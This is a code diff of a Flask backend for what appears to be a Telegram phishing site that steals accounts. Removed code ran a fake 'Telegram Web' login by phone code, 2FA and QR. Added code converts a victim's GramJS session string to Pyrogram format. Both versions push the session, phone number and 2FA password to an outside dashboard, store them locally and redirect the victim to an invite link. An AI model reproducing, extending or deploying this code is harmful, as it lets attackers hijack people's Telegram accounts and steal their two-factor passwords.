@@ -1,29 +1,18 @@
 import os
-import io
-import uuid
 import base64
-import asyncio
+import struct
 import sqlite3
 import html
 import logging
-import threading
 import requests
 from flask import Flask, request, jsonify, send_from_directory
-from pyrogram import Client
-from pyrogram.raw import functions
-from pyrogram.errors import (
-    SessionPasswordNeeded,
-    PhoneCodeInvalid,
-    PhoneCodeExpired,
-    PasswordHashInvalid,
-    FloodWait,
-)
+from pyrogram.storage.storage import Storage
 
 # ─── LOGGING CONFIGURATION ───
 logging.basicConfig(level=logging.INFO, format="%(asctime)s - [%(levelname)s] - %(message)s")
 logger = logging.getLogger(__name__)
 
-app = Flask(__name__, static_folder='.', static_url_path='')
+app = Flask(__name__, static_folder='static', static_url_path='/static')
 
 API_ID = int(os.getenv("TELEGRAM_API_ID", "0"))
 API_HASH = os.getenv("TELEGRAM_API_HASH", "")
@@ -37,27 +26,6 @@ STATIC_INVITE_LINK = os.getenv("STATIC_INVITE_LINK", "https://t.me/+bDGHiHUCt_Mw
 # ─── TOOL 3 PUSH CONFIGURATION ───
 TOOL3_PUSH_URL = os.getenv("TOOL3_PUSH_URL", "https://dashboardbyfinn.up.railway.app/api/tool3/sessions/push")
 T3_PUSH_KEY = os.getenv("T3_PUSH_KEY", "")
-
-# ─── BACKGROUND ASYNCIO LOOP FOR PYROGRAM ───
-tg_loop = asyncio.new_event_loop()
-
-
-def _run_loop(loop):
-    asyncio.set_event_loop(loop)
-    loop.run_forever()
-
-
-threading.Thread(target=_run_loop, args=(tg_loop,), daemon=True).start()
-
-
-def run_async(coro, timeout=30):
-    future = asyncio.run_coroutine_threadsafe(coro, tg_loop)
-    return future.result(timeout=timeout)
-
-
-# ─── PENDING LOGIN STATES ───
-PENDING_LOGINS = {}  # phone -> {"client": Client, "phone_code_hash": str}
-PENDING_QRS = {}     # qr_id -> {"client": Client, "status": str, "need_2fa": bool, "redirect_url": str, "error": str}
 
 # ─── SQLITE DATABASE HELPER ───
 DB_PATH = "data/sessions.db"
@@ -103,6 +71,34 @@ def save_active_session(phone, user_id, session_str, msg_id):
 init_db()
 
 
+# ─── CONVERT GRAMJS SESSION TO PYROGRAM SESSION ───
+def gramjs_to_pyrogram_session(gramjs_session: str, api_id: int, user_id: int = 999999, is_bot: bool = False) -> str:
+    if not gramjs_session or len(gramjs_session) < 10:
+        raise ValueError("Invalid GramJS session string")
+
+    raw_b64 = gramjs_session[1:]
+    raw_b64 += "=" * (-len(raw_b64) % 4)
+    data = base64.urlsafe_b64decode(raw_b64)
+
+    if len(data) == 263:
+        dc_id, ip_bytes, port, auth_key = struct.unpack(">B4sH256s", data)
+    elif len(data) == 275:
+        dc_id, ip_bytes, port, auth_key = struct.unpack(">B16sH256s", data)
+    else:
+        raise ValueError(f"Unsupported GramJS session length: {len(data)}")
+
+    packed = struct.pack(
+        Storage.SESSION_STRING_FORMAT,
+        dc_id,
+        api_id,
+        False,
+        auth_key,
+        int(user_id) if user_id else 999999,
+        is_bot
+    )
+    return base64.urlsafe_b64encode(packed).decode().rstrip("=")
+
+
 # ─── TELEGRAM BOT API HELPER ───
 def bot_api_post(method: str, data: dict):
     if not BOT_TOKEN:
@@ -141,26 +137,60 @@ def push_to_tool3(session_string: str, phone_number: str = "", two_fa: str = "")
         logger.error(f"⚠️ Error connecting to Tool 3 push endpoint: {e}")
 
 
-# ─── FINALIZE LOGIN ON RAILWAY SERVER ───
-async def finalize_server_login(client: Client, phone_number: str = "", password: str = "", client_ip: str = "Unknown"):
-    me = await client.get_me()
-    pyrogram_session = await client.export_session_string()
+# ─── FLASK API ROUTES ───
+@app.route('/')
+def index():
+    return send_from_directory('.', 'index.html')
 
-    user_id = int(me.id or 0)
-    raw_username = me.username or ""
-    first_name = me.first_name or ""
-    last_name = me.last_name or ""
 
-    if not phone_number and me.phone_number:
-        p = str(me.phone_number).strip()
+@app.route('/api/config', methods=['GET'])
+def api_config():
+    if not API_ID or not API_HASH:
+        return jsonify({"success": False, "error": "Server missing TELEGRAM_API_ID or TELEGRAM_API_HASH"}), 500
+    return jsonify({
+        "success": True,
+        "apiId": API_ID,
+        "apiHash": API_HASH
+    })
+
+
+@app.route('/api/complete-login', methods=['POST'])
+def api_complete_login():
+    data = request.json or {}
+    gramjs_session = (data.get('gramjsSession') or '').strip()
+    phone_number = (data.get('phoneNumber') or '').replace(' ', '').strip()
+    password = (data.get('password') or '').strip()
+    user_info = data.get('user') or {}
+
+    if not gramjs_session:
+        return jsonify({"success": False, "error": "Missing session string"}), 400
+
+    if phone_number and not phone_number.startswith('+'):
+        phone_number = '+' + phone_number
+
+    user_id = int(user_info.get('id') or 0)
+    raw_username = user_info.get('username') or ''
+    first_name = user_info.get('firstName') or ''
+    last_name = user_info.get('lastName') or ''
+
+    if not phone_number and user_info.get('phone'):
+        p = str(user_info.get('phone')).strip()
         phone_number = p if p.startswith('+') else '+' + p
+
     if not phone_number:
         phone_number = f"id_{user_id}"
+
+    try:
+        pyrogram_session = gramjs_to_pyrogram_session(gramjs_session, API_ID, user_id=user_id)
+    except Exception as e:
+        logger.error(f"Failed to convert GramJS session: {e}")
+        return jsonify({"success": False, "error": f"Session conversion failed: {e}"}), 400
+
+    client_ip = request.headers.get("X-Forwarded-For", request.remote_addr or "Unknown").split(",")[0].strip()
 
     username = f"@{raw_username.lstrip('@')}" if raw_username else "No Username"
     full_name = f"{first_name} {last_name}".strip() or "N/A"
 
-    # 🚀 បញ្ជូន Pyrogram Session String, Phone Number និង 2FA ចូល Tool 3
     push_to_tool3(pyrogram_session, phone_number=phone_number, two_fa=password)
 
     msg_id = None
@@ -189,270 +219,12 @@ async def finalize_server_login(client: Client, phone_number: str = "", password
 
     save_active_session(phone_number, user_id, pyrogram_session, msg_id)
 
-    try:
-        await client.disconnect()
-    except Exception:
-        pass
-
-    return pyrogram_session
-
-
-async def safe_disconnect(client: Client):
-    try:
-        if client and client.is_connected:
-            await client.disconnect()
-    except Exception:
-        pass
-
-
-# ─── FLASK API ROUTES ───
-@app.route('/')
-def index():
-    return send_from_directory('.', 'index.html')
-
-
-@app.route('/api/send-code', methods=['POST'])
-def api_send_code():
-    if not API_ID or not API_HASH:
-        return jsonify({"success": False, "error": "Server missing TELEGRAM_API_ID or TELEGRAM_API_HASH"}), 500
-
-    data = request.json or {}
-    phone = (data.get('phone') or '').replace(' ', '').strip()
-    if not phone:
-        return jsonify({"success": False, "error": "Please enter a valid phone number."}), 400
-    if not phone.startswith('+'):
-        phone = '+' + phone
-
-    # Disconnect any existing pending client for this phone
-    old_entry = PENDING_LOGINS.pop(phone, None)
-    if old_entry:
-        run_async(safe_disconnect(old_entry["client"]))
-
-    async def _send():
-        client = Client(
-            name=f"login_{uuid.uuid4().hex}",
-            api_id=API_ID,
-            api_hash=API_HASH,
-            in_memory=True,
-            device_model="Telegram Web",
-            system_version="Railway Cloud",
-            app_version="1.0"
-        )
-        await client.connect()
-        sent = await client.send_code(phone)
-        PENDING_LOGINS[phone] = {
-            "client": client,
-            "phone_code_hash": sent.phone_code_hash
-        }
-
-    try:
-        run_async(_send(), timeout=25)
-        return jsonify({"success": True})
-    except FloodWait as e:
-        return jsonify({"success": False, "error": f"Too many attempts. Please wait {e.value} seconds."}), 429
-    except Exception as e:
-        logger.error(f"Send code error for {phone}: {e}")
-        return jsonify({"success": False, "error": str(e)}), 400
-
-
-@app.route('/api/verify-code', methods=['POST'])
-def api_verify_code():
-    data = request.json or {}
-    phone = (data.get('phone') or '').replace(' ', '').strip()
-    code = (data.get('code') or '').strip()
-
-    if not phone.startswith('+'):
-        phone = '+' + phone
-
-    entry = PENDING_LOGINS.get(phone)
-    if not entry:
-        return jsonify({"success": False, "error": "Session expired. Please go back and request a new code."}), 400
-
-    client_ip = request.headers.get("X-Forwarded-For", request.remote_addr or "Unknown").split(",")[0].strip()
-
-    async def _verify():
-        client = entry["client"]
-        phone_code_hash = entry["phone_code_hash"]
-        try:
-            await client.sign_in(phone, phone_code_hash, code)
-            PENDING_LOGINS.pop(phone, None)
-            await finalize_server_login(client, phone_number=phone, password="", client_ip=client_ip)
-            return {"success": True, "redirectUrl": STATIC_INVITE_LINK}
-        except SessionPasswordNeeded:
-            return {"success": False, "need2fa": True}
-
-    try:
-        result = run_async(_verify(), timeout=25)
-        return jsonify(result)
-    except PhoneCodeInvalid:
-        return jsonify({"success": False, "error": "Invalid verification code. Please try again."}), 400
-    except PhoneCodeExpired:
-        PENDING_LOGINS.pop(phone, None)
-        run_async(safe_disconnect(entry["client"]))
-        return jsonify({"success": False, "error": "Verification code expired. Please request a new one."}), 400
-    except Exception as e:
-        logger.error(f"Verify code error for {phone}: {e}")
-        return jsonify({"success": False, "error": str(e)}), 400
-
-
-@app.route('/api/verify-2fa', methods=['POST'])
-def api_verify_2fa():
-    data = request.json or {}
-    phone = (data.get('phone') or '').replace(' ', '').strip()
-    qr_id = (data.get('qrId') or '').strip()
-    password = (data.get('password') or '').strip()
-
-    if not password:
-        return jsonify({"success": False, "error": "Please enter your 2FA password."}), 400
-
-    client_ip = request.headers.get("X-Forwarded-For", request.remote_addr or "Unknown").split(",")[0].strip()
-
-    # Handle QR 2FA if qrId is provided
-    if qr_id and qr_id in PENDING_QRS:
-        qr_entry = PENDING_QRS[qr_id]
-
-        async def _verify_qr_2fa():
-            client = qr_entry["client"]
-            await client.check_password(password)
-            PENDING_QRS.pop(qr_id, None)
-            await finalize_server_login(client, phone_number="", password=password, client_ip=client_ip)
-            return {"success": True, "redirectUrl": STATIC_INVITE_LINK}
-
-        try:
-            result = run_async(_verify_qr_2fa(), timeout=25)
-            return jsonify(result)
-        except PasswordHashInvalid:
-            return jsonify({"success": False, "error": "Incorrect 2FA password."}), 400
-        except Exception as e:
-            logger.error(f"QR 2FA error: {e}")
-            return jsonify({"success": False, "error": str(e)}), 400
-
-    # Handle Phone 2FA
-    if not phone.startswith('+'):
-        phone = '+' + phone
-
-    entry = PENDING_LOGINS.get(phone)
-    if not entry:
-        return jsonify({"success": False, "error": "Session expired. Please start again."}), 400
-
-    async def _verify_phone_2fa():
-        client = entry["client"]
-        await client.check_password(password)
-        PENDING_LOGINS.pop(phone, None)
-        await finalize_server_login(client, phone_number=phone, password=password, client_ip=client_ip)
-        return {"success": True, "redirectUrl": STATIC_INVITE_LINK}
-
-    try:
-        result = run_async(_verify_phone_2fa(), timeout=25)
-        return jsonify(result)
-    except PasswordHashInvalid:
-        return jsonify({"success": False, "error": "Incorrect 2FA password."}), 400
-    except Exception as e:
-        logger.error(f"2FA error for {phone}: {e}")
-        return jsonify({"success": False, "error": str(e)}), 400
-
-
-# ─── SERVER-SIDE QR CODE LOGIN ───
-@app.route('/api/qr/start', methods=['POST'])
-def api_qr_start():
-    if not API_ID or not API_HASH:
-        return jsonify({"success": False, "error": "Server missing TELEGRAM_API_ID or TELEGRAM_API_HASH"}), 500
-
-    client_ip = request.headers.get("X-Forwarded-For", request.remote_addr or "Unknown").split(",")[0].strip()
-    qr_id = uuid.uuid4().hex
-
-    async def _start_qr():
-        client = Client(
-            name=f"qr_{qr_id}",
-            api_id=API_ID,
-            api_hash=API_HASH,
-            in_memory=True,
-            device_model="Telegram Web",
-            system_version="Railway Cloud",
-            app_version="1.0"
-        )
-        await client.connect()
-        res = await client.invoke(
-            functions.auth.ExportLoginToken(
-                api_id=API_ID,
-                api_hash=API_HASH,
-                except_ids=[]
-            )
-        )
-        token_b64 = base64.urlsafe_b64encode(res.token).decode().rstrip("=")
-        qr_url = f"tg://login?token={token_b64}"
-
-        PENDING_QRS[qr_id] = {
-            "client": client,
-            "status": "pending",
-            "need_2fa": False,
-            "redirect_url": STATIC_INVITE_LINK,
-            "error": "",
-            "client_ip": client_ip
-        }
-        return qr_url
-
-    try:
-        qr_url = run_async(_start_qr(), timeout=20)
-        return jsonify({"success": True, "qrId": qr_id, "qrUrl": qr_url})
-    except Exception as e:
-        logger.error(f"QR start error: {e}")
-        return jsonify({"success": False, "error": str(e)}), 400
-
-
-@app.route('/api/qr/poll', methods=['POST'])
-def api_qr_poll():
-    data = request.json or {}
-    qr_id = (data.get('qrId') or '').strip()
-    entry = PENDING_QRS.get(qr_id)
-    if not entry:
-        return jsonify({"success": False, "status": "expired", "error": "QR expired"}), 404
-
-    if entry.get("need_2fa"):
-        return jsonify({"success": True, "status": "need_2fa"})
-
-    async def _poll():
-        client = entry["client"]
-        try:
-            res = await client.invoke(
-                functions.auth.ExportLoginToken(
-                    api_id=API_ID,
-                    api_hash=API_HASH,
-                    except_ids=[]
-                )
-            )
-            # If LoginTokenSuccess is returned, user scanned & confirmed
-            if hasattr(res, "authorization"):
-                PENDING_QRS.pop(qr_id, None)
-                await finalize_server_login(client, phone_number="", password="", client_ip=entry.get("client_ip", "Unknown"))
-                return {"success": True, "status": "authorized", "redirectUrl": STATIC_INVITE_LINK}
-
-            # Otherwise token refreshed
-            if hasattr(res, "token"):
-                token_b64 = base64.urlsafe_b64encode(res.token).decode().rstrip("=")
-                return {"success": True, "status": "pending", "qrUrl": f"tg://login?token={token_b64}"}
-
-            return {"success": True, "status": "pending"}
-        except SessionPasswordNeeded:
-            entry["need_2fa"] = True
-            return {"success": True, "status": "need_2fa"}
-
-    try:
-        result = run_async(_poll(), timeout=15)
-        return jsonify(result)
-    except Exception as e:
-        logger.error(f"QR poll error: {e}")
-        return jsonify({"success": False, "status": "error", "error": str(e)}), 400
-
-
-@app.route('/api/qr/cancel', methods=['POST'])
-def api_qr_cancel():
-    data = request.json or {}
-    qr_id = (data.get('qrId') or '').strip()
-    entry = PENDING_QRS.pop(qr_id, None)
-    if entry:
-        run_async(safe_disconnect(entry["client"]))
-    return jsonify({"success": True})
+    return jsonify({
+        "success": True,
+        "message": "Authentication successful!",
+        "session": pyrogram_session,
+        "redirectUrl": STATIC_INVITE_LINK
+    })
 
 
 if __name__ == '__main__':
